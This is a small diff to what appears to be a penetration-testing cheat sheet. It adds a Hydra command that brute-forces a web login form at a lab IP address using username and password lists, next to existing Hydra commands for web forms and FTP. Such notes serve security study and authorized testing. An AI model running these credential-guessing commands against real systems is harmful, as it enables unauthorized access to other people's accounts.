@@ -3,6 +3,10 @@
 ### http-post-form
 `hydra -l name -P rockyou.txt $ip http-post-form "/login:username=^USER^&password=^PASS^:F=incorrect" -V`
 
+```bash
+hydra -L usernames.txt -P passwords.txt -f -v 10.10.33.144 http-post-form "/login.php:username=^USER^&password=^PASS^:Please enter the correct credentials"
+```
+
 ### ftp
 `hydra -t 4 -l name -P rockyou.txt -vV $ip ftp -s non-default-port`
 
